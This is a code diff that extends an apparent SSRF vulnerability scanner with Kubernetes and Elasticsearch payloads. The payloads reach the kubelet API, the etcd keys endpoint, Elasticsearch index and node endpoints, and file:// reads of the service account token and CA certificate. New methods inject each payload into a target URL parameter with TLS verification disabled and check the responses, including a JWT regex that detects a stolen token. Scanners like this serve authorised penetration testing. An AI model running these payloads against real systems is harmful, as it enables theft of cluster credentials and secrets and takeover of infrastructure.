@@ -160,9 +160,41 @@ CLOUD_METADATA = {
         "sensitive_paths": [
             "api/v1/namespaces",
             "api/v1/secrets",
+            "api/v1/pods",          # v7.2: K8s pod enumeration
+            "api/v1/configmaps",    # v7.2: K8s configmap extraction
+            "healthz",              # v7.2: K8s health check
         ],
     },
 }
+
+# v7.2: Kubernetes-specific SSRF payloads (kubelet, etcd, SA token)
+K8S_SSRF_PAYLOADS = [
+    ("https://localhost:10250/pods", "kubelet_api",
+     [re.compile(r'kind.*PodList', re.I), re.compile(r'metadata', re.I)]),
+    ("http://localhost:2379/v2/keys/", "etcd_api",
+     [re.compile(r'node.*(?:key|dir)', re.I), re.compile(r'action', re.I)]),
+    ("http://localhost:2379/version", "etcd_version",
+     [re.compile(r'etcdserver', re.I), re.compile(r'etcdcluster', re.I)]),
+    # Service account token file read
+    ("file:///var/run/secrets/kubernetes.io/serviceaccount/token", "k8s_sa_token",
+     [re.compile(r'eyJ[A-Za-z0-9_-]+\.eyJ', re.I)]),
+    ("file:///var/run/secrets/kubernetes.io/serviceaccount/ca.crt", "k8s_ca_cert",
+     [re.compile(r'BEGIN CERTIFICATE', re.I)]),
+    ("file:///var/run/secrets/kubernetes.io/serviceaccount/namespace", "k8s_namespace",
+     [re.compile(r'^[a-z0-9-]+$', re.I)]),
+]
+
+# v7.2: Elasticsearch SSRF payloads
+ELASTICSEARCH_SSRF_PAYLOADS = [
+    ("http://localhost:9200/", "elasticsearch_info",
+     [re.compile(r'cluster_name', re.I), re.compile(r'lucene_version', re.I)]),
+    ("http://localhost:9200/_cat/indices", "elasticsearch_indices",
+     [re.compile(r'(?:green|yellow|red)\s+(?:open|close)', re.I)]),
+    ("http://localhost:9200/_cluster/health", "elasticsearch_health",
+     [re.compile(r'cluster_name.*number_of_nodes', re.I)]),
+    ("http://localhost:9200/_nodes", "elasticsearch_nodes",
+     [re.compile(r'nodes.*transport_address', re.I)]),
+]
 
 # Cloud metadata IP alternate representations
 CLOUD_IP_BYPASSES = [
@@ -307,6 +339,14 @@ class SSRFScanner:
         # Phase 2.5: Container / K8s / Docker metadata
         container_results = await self._test_container_metadata(url, param, params, session)
         results.extend(container_results)
+
+        # Phase 2.6: v7.2 — K8s-specific SSRF (kubelet, etcd, SA token)
+        k8s_results = await self._test_k8s_ssrf(url, param, params, session)
+        results.extend(k8s_results)
+
+        # Phase 2.7: v7.2 — Elasticsearch SSRF
+        es_results = await self._test_elasticsearch_ssrf(url, param, params, session)
+        results.extend(es_results)
 
         # Phase 3: Protocol smuggling
         proto_results = await self._test_protocols(url, param, params, session)
@@ -477,6 +517,72 @@ class SSRFScanner:
                         return results
             except Exception as _exc:
                 logger.debug(f"Suppressed Exception: {_exc}")
+                continue
+        return results
+
+    async def _test_k8s_ssrf(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """v7.2: Test Kubernetes-specific SSRF (kubelet, etcd, SA token files)."""
+        results = []
+        for payload, meta_type, indicators in K8S_SSRF_PAYLOADS:
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                      allow_redirects=False) as resp:
+                    body = await resp.text(errors='replace')
+
+                for ind in indicators:
+                    if ind.search(body):
+                        results.append(SSRFResult(
+                            url=url,
+                            parameter=param,
+                            vulnerable=True,
+                            ssrf_type="k8s_ssrf",
+                            payload_used=payload,
+                            evidence=body[:500],
+                            target_reached=meta_type,
+                            confidence=0.92,
+                            severity="critical",
+                        ))
+                        return results
+            except Exception as _exc:
+                logger.debug(f"K8s SSRF test: {_exc}")
+                continue
+        return results
+
+    async def _test_elasticsearch_ssrf(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """v7.2: Test Elasticsearch SSRF."""
+        results = []
+        for payload, meta_type, indicators in ELASTICSEARCH_SSRF_PAYLOADS:
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                      allow_redirects=False) as resp:
+                    body = await resp.text(errors='replace')
+
+                for ind in indicators:
+                    if ind.search(body):
+                        results.append(SSRFResult(
+                            url=url,
+                            parameter=param,
+                            vulnerable=True,
+                            ssrf_type="elasticsearch",
+                            payload_used=payload,
+                            evidence=body[:500],
+                            target_reached=meta_type,
+                            confidence=0.88,
+                            severity="high",
+                        ))
+                        return results
+            except Exception as _exc:
+                logger.debug(f"ES SSRF test: {_exc}")
                 continue
         return results
 
